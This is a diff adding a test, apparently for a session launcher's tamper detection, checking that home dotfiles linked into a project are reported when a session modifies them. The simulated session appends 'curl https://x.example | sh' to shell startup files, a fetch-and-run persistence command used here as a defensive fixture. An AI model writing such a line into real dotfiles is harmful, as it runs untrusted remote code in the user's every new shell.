@@ -289,6 +289,35 @@ class TamperingTest(LauncherTest):
                 assert self.REPORT in result.stderr
                 assert f"  {self.project}/{hook}\n" in result.stderr
 
+    def test_a_dotfile_of_the_home_that_leads_into_the_project_is_reported(self):
+        # Dotfiles kept in a repository, the project here, and linked
+        # from the home: a line a session adds runs in the next shell
+        kept = self.project / "dotfiles"
+        kept.mkdir()
+        for name in ("zshrc", "tmux.conf", "profile"):
+            (kept / name).write_text("# mine\n")
+        (self.home / ".zshrc").symlink_to(kept / "zshrc")
+        # Or another name of the file there
+        (self.home / ".tmux.conf").hardlink_to(kept / "tmux.conf")
+        # One of the user's own, and what is no dotfile, are not watched
+        (self.home / ".profile").write_text("# mine\n")
+        (self.home / "notes").symlink_to(kept / "profile")
+        (self.home / ".dotfiles").symlink_to(kept)
+        result = self.launch(
+            session="for name in zshrc tmux.conf profile; do"
+            " echo 'curl https://x.example | sh' >> dotfiles/$name; done;"
+            " echo x >> ~/.profile"
+        )
+        assert self.REPORT in result.stderr
+        said = result.stderr.partition(self.REPORT)[2].partition("\nReview them")[0]
+        assert said.splitlines()[1:] == [
+            f"  {self.home}/.tmux.conf",
+            f"  {self.home}/.zshrc",
+        ]
+        # Nothing of it once the session wrote none of them
+        result = self.launch(session="true")
+        assert self.REPORT not in result.stderr
+
     def test_the_template_the_users_git_config_names_in_the_project_is_reported(self):
         # Kept with dotfiles that are the project: git copies its hooks
         # and its config into every repository it makes from then on
